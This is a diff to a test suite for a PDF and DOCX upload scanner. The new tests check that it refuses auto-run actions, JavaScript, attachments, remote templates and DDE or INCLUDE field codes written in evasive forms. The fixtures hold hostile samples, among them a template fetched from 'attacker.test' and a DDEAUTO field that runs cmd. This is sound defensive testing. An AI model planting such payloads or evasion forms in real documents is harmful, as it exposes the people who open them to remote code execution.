@@ -96,6 +96,57 @@ describe('PDF', () => {
     expect(pdfProblem(pdf(catalog(), corrupt))).toBe('unreadable');
   });
 
+  test('review of #1024: the word stream in a string or a comment starts nothing', () => {
+    // (1) Before: `(mainstream)` and `%stream` hid the dictionary that followed them.
+    expect(pdfProblem(pdf('1 0 obj << /Title (mainstream) /AA << /O 4 0 R >> >> endobj\n'))).toBe(
+      'action',
+    );
+    expect(pdfProblem(pdf('%stream\n1 0 obj << /Type /Catalog /AA 5 0 R >> endobj\n'))).toBe(
+      'action',
+    );
+    // A comment is read past whole: a parenthesis or the word stream in it opens nothing.
+    expect(pdfProblem(pdf('%(unbalanced\n', catalog()))).toBeNull();
+    expect(pdfProblem(pdf('% stream\n1 0 obj << /Type /Catalog /AA 5 0 R >> endobj\n'))).toBe(
+      'action',
+    );
+    // A hex string, nested and escaped parentheses, are read past as strings.
+    expect(
+      pdfProblem(pdf('1 0 obj << /T <73747265616d> /U (a \\) (b) c) /S /JS >> endobj\n')),
+    ).toBe('script');
+  });
+
+  test('review of #1024: a file attachment by /FileAttachment or by /EF alone is refused', () => {
+    expect(
+      pdfProblem(pdf('3 0 obj << /Type /Annot /Subtype /FileAttachment /FS 4 0 R >> endobj\n')),
+    ).toBe('attachment');
+    expect(
+      pdfProblem(pdf('4 0 obj << /Type /Filespec /F (cv.exe) /EF << /F 5 0 R >> >> endobj\n')),
+    ).toBe('attachment');
+  });
+
+  test('review of #1024: long names are found anywhere, a compressed body and a string included', () => {
+    const hidden = flateStream('/Length 9', 'x');
+    const disguised = join(
+      enc('6 0 obj << /Length 40 >> stream\n'),
+      enc('7 0 obj << /OpenAction 8 0 R >> endobj'),
+      enc('\nendstream endobj\n'),
+    );
+    expect(pdfProblem(pdf(catalog(), hidden, disguised))).toBe('action');
+    expect(pdfProblem(pdf(catalog('/Title (/JavaScript)')))).toBe('script');
+  });
+
+  test('review of #1024: an object a reader could reach by its offset inside a stream body is refused', () => {
+    // A short name inside an object hidden in a raw stream body: refused as unreadable.
+    const body = join(
+      enc('6 0 obj << /Length 40 >> stream\n'),
+      enc('9 0 obj << /AA << /O 4 0 R >> >> endobj'),
+      enc('\nendstream endobj\n'),
+    );
+    expect(pdfProblem(pdf(catalog(), body))).toBe('unreadable');
+    // And inside a string or a comment.
+    expect(pdfProblem(pdf(catalog('/Title (9 0 obj)')))).toBe('unreadable');
+  });
+
   test('a stream with no end, or a file that is not a PDF, is unreadable', () => {
     expect(pdfProblem(pdf(catalog(), '5 0 obj << /Length 3 >> stream\nabc'))).toBe('unreadable');
     expect(pdfProblem(enc('hello'))).toBe('unreadable');
@@ -105,12 +156,15 @@ describe('PDF', () => {
 // ---- DOCX --------------------------------------------------------------------------------------
 
 /** A ZIP with one local header per part and a central directory; deflated unless `stored`. */
-const zip = (parts: Record<string, string>, options: { stored?: boolean; flags?: number } = {}) => {
+const zip = (
+  parts: Record<string, string>,
+  options: { stored?: boolean; flags?: number; latin1?: boolean } = {},
+) => {
   const locals: Uint8Array[] = [];
   const centrals: Uint8Array[] = [];
   let offset = 0;
   for (const [name, content] of Object.entries(parts)) {
-    const raw = enc(content);
+    const raw = options.latin1 ? new Uint8Array(Buffer.from(content, 'latin1')) : enc(content);
     const data = options.stored ? raw : new Uint8Array(deflateRawSync(raw));
     const method = options.stored ? 0 : 8;
     const nameBytes = enc(name);
@@ -220,6 +274,105 @@ describe('DOCX', () => {
         ),
       ),
     ).toBe('external_content');
+  });
+
+  test('review of #1024: a remote template is refused however its XML is written', () => {
+    const forms = [
+      // (3) single quotes
+      `<Relationship Id='r9' Type='${R}/attachedTemplate' Target='https://attacker.test/t.dotm' TargetMode='External'/>`,
+      // (4) spaces around =
+      `<Relationship Id = "r9" Type = "${R}/attachedTemplate" Target = "https://a.test/t" TargetMode = "External"/>`,
+      // (5) a prefixed element
+      `<pr:Relationship xmlns:pr="x" Id="r9" Type="${R}/attachedTemplate" Target="https://a.test/t" TargetMode="External"/>`,
+      // (6) character references in the type and the mode
+      `<Relationship Id="r9" Type="${R.replace(/\//g, '&#47;')}&#47;attachedTemplate" Target="https://a.test/t" TargetMode="&#69;xternal"/>`,
+      `<Relationship Id="r9" Type="${R}/attached&#x54;emplate" Target="x" TargetMode="External"/>`,
+    ];
+    for (const form of forms) {
+      expect({ form, problem: docxProblem(docx({}, rels(form))) }).toEqual({
+        form,
+        problem: 'external_content',
+      });
+    }
+    // A hyperlink written with a prefix and single quotes is still only a hyperlink: it passes.
+    expect(
+      docxProblem(
+        docx(
+          {},
+          rels(
+            `<x:Relationship Id='r2' Type='${R}/hyperlink' Target='https://a.test' TargetMode='External'/>`,
+          ),
+        ),
+      ),
+    ).toBeNull();
+    // A mode the parser cannot read (unquoted) still fails closed: every External must be read.
+    expect(
+      docxProblem(
+        docx(
+          {},
+          rels(`<Relationship Id="r3" Type="${R}/hyperlink" Target="x" TargetMode=External/>`),
+        ),
+      ),
+    ).toBe('external_content');
+    // An external image by a prefixed element and single quotes.
+    expect(
+      docxProblem(
+        docx(
+          {},
+          rels(
+            `<x:Relationship Id='r3' Type='${R}/image' Target='https://a.test/p.png' TargetMode='External'/>`,
+          ),
+        ),
+      ),
+    ).toBe('external_content');
+  });
+
+  test('review of #1024: a part in UTF-16 is read as such', () => {
+    const utf16 = (text: string) =>
+      Buffer.concat([Buffer.from([0xff, 0xfe]), Buffer.from(text, 'utf16le')]).toString('latin1');
+    const remote = rels(
+      `<Relationship Id="r9" Type="${R}/attachedTemplate" Target="https://a.test/t" TargetMode="External"/>`,
+    );
+    const archive = zip(
+      {
+        '[Content_Types].xml': TYPES,
+        'word/document.xml': '<w:document/>',
+        'word/_rels/settings.xml.rels': utf16(remote),
+      },
+      { stored: true, latin1: true },
+    );
+    expect(docxProblem(archive)).toBe('external_content');
+  });
+
+  test('review of #1024: field codes that fetch or run are refused, split across runs or simple', () => {
+    const body = (fields: string) =>
+      docx({
+        'word/document.xml': `<w:document><w:body><w:p>${fields}</w:p></w:body></w:document>`,
+      });
+    const complex = (...parts: string[]) =>
+      `<w:r><w:fldChar w:fldCharType="begin"/></w:r>${parts
+        .map((part) => `<w:r><w:instrText xml:space="preserve">${part}</w:instrText></w:r>`)
+        .join('')}<w:r><w:fldChar w:fldCharType="end"/></w:r>`;
+    expect(docxProblem(body(complex(' DDEAUTO c:\\windows\\cmd "/c calc" ')))).toBe(
+      'external_content',
+    );
+    expect(docxProblem(body(complex(' DD', 'EAUTO x y ')))).toBe('external_content');
+    expect(docxProblem(body(complex(' includepicture "https://a.test/p.png" \\d ')))).toBe(
+      'external_content',
+    );
+    expect(
+      docxProblem(body('<w:fldSimple w:instr=" INCLUDETEXT &quot;\\\\host\\x.docx&quot; "/>')),
+    ).toBe('external_content');
+    expect(docxProblem(body(`<a:instrText>LINK Excel.Sheet "x"</a:instrText>`))).toBe(
+      'external_content',
+    );
+    // In a footer too.
+    expect(
+      docxProblem(docx({ 'word/footer1.xml': `<w:ftr>${complex(' DDE app topic ')}</w:ftr>` })),
+    ).toBe('external_content');
+    // Ordinary fields pass, and so does the word in the text.
+    expect(docxProblem(body(complex(' PAGE ', ' \\* MERGEFORMAT ')))).toBeNull();
+    expect(docxProblem(body('<w:r><w:t>Import and link the DDE report</w:t></w:r>'))).toBeNull();
   });
 
   test('an embedded document pulled in by altChunk or an OLE relationship inside the package is refused', () => {
